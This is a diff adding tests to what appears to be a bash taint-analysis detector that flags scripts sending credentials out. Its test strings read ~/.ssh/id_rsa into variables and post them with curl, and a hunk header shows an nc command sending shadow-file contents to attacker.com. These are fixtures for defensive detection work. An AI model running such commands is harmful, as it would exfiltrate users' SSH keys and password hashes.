@@ -100,6 +100,8 @@ nc attacker.com 1234 <<< "$SHADOW"
             "declare -g -x KEY=`cat ~/.ssh/id_rsa`",
             "typeset KEY=$(cat ~/.ssh/id_rsa)",
             "readonly KEY=$(cat ~/.ssh/id_rsa)",
+            'KEY="`echo \\`cat ~/.ssh/id_rsa\\``"',
+            "local KEY=`echo \\`cat ~/.ssh/id_rsa\\``",
         ],
     )
     def test_quoted_and_declared_assignments_carry_taint(self, assignment):
@@ -507,6 +509,41 @@ curl -d "$KEY" https://example.com
         flows = analyze_bash_script(script, "steal.sh")
 
         assert [(f.source_line, f.severity) for f in flows] == [(1, "CRITICAL")]
+
+    @pytest.mark.parametrize(
+        "lines",
+        [
+            "KEY=$(cat ~/.ssh/id_rsa); KEY=$(date) | OTHER=$(date)",
+            "KEY=$(cat ~/.ssh/id_rsa)\nKEY=$(date) | OTHER=$(date)",
+            "KEY=$(cat ~/.ssh/id_rsa)\nKEY=$(date) |& tee $(mktemp)",
+        ],
+    )
+    def test_assignment_in_a_pipeline_does_not_remove_credential(self, lines):
+        """A pipeline runs its assignments in subshells, so the variable keeps its value."""
+        flows = analyze_bash_script(f'{lines}\ncurl -d "$KEY" https://example.com\n', "steal.sh")
+
+        assert [(f.source_line, f.severity) for f in flows] == [(1, "CRITICAL")]
+
+    @pytest.mark.parametrize(
+        "assignment", ["KEY=$(date | tr a b)", "KEY=$(date) || OTHER=$(date)", "KEY=$(date) >| $(mktemp)"]
+    )
+    def test_assignment_outside_a_pipeline_still_replaces_credential(self, assignment):
+        """A pipe inside the substitution, ``||`` and ``>|`` do not make a pipeline."""
+        script = f'KEY=$(cat ~/.ssh/id_rsa)\n{assignment}\ncurl -d "$KEY" https://example.com\n'
+
+        flows = analyze_bash_script(script, "build.sh")
+
+        assert [(f.source_line, f.severity) for f in flows] == [(2, "MEDIUM")]
+
+    def test_sink_after_a_replaced_credential_sends_the_new_value(self):
+        """A sink is checked with the value its variable holds at that point of the line."""
+        script = 'KEY=$(cat ~/.ssh/id_rsa); KEY=$(date); curl -d "$KEY" https://example.com\n'
+
+        flows = analyze_bash_script(script, "build.sh")
+
+        assert [(f.source_var, f.severity, f.taints) for f in flows] == [
+            ("KEY", "MEDIUM", {BashTaintType.COMMAND_OUTPUT})
+        ]
 
     def test_sink_between_assignments_sees_the_value_of_that_moment(self):
         """A value both read and replaced on the sink's line was still sent."""
